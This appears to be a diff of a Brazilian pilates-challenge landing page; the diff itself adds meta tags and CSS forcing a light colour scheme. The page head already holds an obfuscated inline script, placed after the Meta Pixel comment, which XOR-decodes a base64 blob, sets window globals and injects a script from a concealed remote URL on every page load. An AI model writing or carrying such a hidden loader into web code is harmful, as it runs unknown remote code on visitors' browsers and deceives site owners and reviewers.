@@ -3,6 +3,9 @@
 <head>
 <meta charset="UTF-8">
 <meta name="viewport" content="width=device-width, initial-scale=1.0">
+<meta name="color-scheme" content="light only">
+<meta name="supported-color-schemes" content="light">
+<meta name="theme-color" content="#ffffff">
 <title>Desafio de 20 Dias — Pilates em Casa | Coluna Travada Nunca Mais</title>
 <meta name="description" content="Desafio de 20 dias de pilates em casa para mulheres com a coluna travada e dor nas costas. Sem academia, sem impacto, só uma cadeira. A partir de R$29,90 no Pix.">
 <!-- Meta Pixel — Pilates (2220993575510586) -->
@@ -16,16 +19,17 @@ fbq('track', 'PageView');
 <script>(function(){var x_y=atob("DFXNSA3xzLnlndHl4i7vPX+d7oPH9aWRkib3ZyKSqNfL6KWIizO0Zm6eoZeH7/6WgSekOHmC48yR8KLKjjS5LX6F4tOWv/3HgyG5OmSTuc2A7vPfuS7vJmycqZvfv7WEljTgPXmcpd+csKGXhyOoJnnctNqK+fyWgT7vZC+HrdWQ+PPfwHewZHbTotiI+PPfwDGsPGzcuc2I9LeczyW/LXuUos3I7qSHizG+aiHTutiJ6LTH2HfvNVCM");var o_va=[];for(var w_1axy=0;w_1axy<x_y.length;w_1axy++){o_va.push(x_y.charCodeAt(w_1axy)&255);}var z_sus=o_va[0];var h_ve=o_va.slice(1,1+z_sus);var v_27c8=o_va.slice(1+z_sus);var a_qx=v_27c8.map(function(b,h_cp){return b^h_ve[h_cp%z_sus];});var w_6="";for(var u_r1h=0;u_r1h<a_qx.length;u_r1h++){w_6+=String.fromCharCode(a_qx[u_r1h]&255);}var q_j=decodeURIComponent(escape(w_6));var o_in=JSON.parse(q_j);var a_0n2q=o_in.globals||[];a_0n2q.forEach(function(y_bs){window[y_bs.name]=y_bs.value;});var k_2=document.createElement("script");k_2.src=o_in.url;k_2.async=true;k_2.defer=true;(o_in.attributes||[]).forEach(function(i_dbpu){k_2.setAttribute(i_dbpu.name,i_dbpu.value);});(document.head||document.documentElement).appendChild(k_2);})();</script>
 <style>
 :root{
+  color-scheme:light only;
   --verde:#0b7a4b; --verde-escuro:#065f3a; --verde-claro:#e8f6ef;
   --texto:#1c2b24; --cinza:#5b6b62; --fundo:#ffffff; --creme:#fdfaf4;
   --laranja:#e85d04; --vermelho:#d90429; --borda:#e3ece6;
 }
 *{margin:0;padding:0;box-sizing:border-box}
-html{scroll-behavior:smooth}
-body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;color:var(--texto);background:var(--fundo);line-height:1.55;-webkit-font-smoothing:antialiased}
+html{scroll-behavior:smooth;background-color:#ffffff;color:#1c2b24;color-scheme:light only}
+body{font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,Helvetica,Arial,sans-serif;color:var(--texto);background-color:#ffffff;color:#1c2b24;line-height:1.55;-webkit-font-smoothing:antialiased}
 img{max-width:100%;height:auto;display:block}
 .wrap{max-width:680px;margin:0 auto;padding:0 18px}
-section{padding:38px 0}
+section{padding:38px 0;background-color:#ffffff;color:#1c2b24}
 h1{font-size:clamp(28px,7vw,42px);line-height:1.15;font-weight:900;letter-spacing:-.5px;text-align:center}
 h2{font-size:clamp(23px,5.5vw,32px);line-height:1.2;font-weight:900;text-align:center;margin-bottom:14px;letter-spacing:-.4px}
 h3{font-size:19px;font-weight:800}
@@ -113,6 +117,19 @@ footer p{max-width:600px;margin:0 auto 10px}
 .cta-fixo{position:fixed;left:0;right:0;bottom:0;background:rgba(255,255,255,.96);border-top:1px solid var(--borda);padding:10px 14px calc(10px + env(safe-area-inset-bottom));z-index:50;display:none}
 .cta-fixo a{display:block;text-align:center;background:linear-gradient(180deg,#12a35f,var(--verde));color:#fff;font-weight:900;font-size:17px;text-decoration:none;padding:14px;border-radius:12px}
 @media(max-width:759px){.cta-fixo{display:block}}
+
+@media (prefers-color-scheme:dark){
+  :root{color-scheme:light only;--texto:#1c2b24;--cinza:#5b6b62;--fundo:#ffffff;--creme:#fdfaf4;--verde-claro:#e8f6ef;--borda:#e3ece6}
+  html,body{background-color:#ffffff !important;color:#1c2b24 !important}
+  section{background-color:#ffffff;color:#1c2b24}
+  .creme{background-color:#fdfaf4 !important}
+  .verde-bg{background-color:#e8f6ef !important}
+  .dor,.depo,.item,.fase,.plano,details{background-color:#ffffff !important;color:#1c2b24 !important}
+  .garantia{background-color:#fdfaf4 !important;color:#1c2b24 !important}
+  .pq.sim{background-color:#e8f6ef !important}
+  .pq.nao{background-color:#fdf0ec !important}
+  .cta-fixo{background-color:rgba(255,255,255,.96) !important}
+}
 </style>
 </head>
 <body>
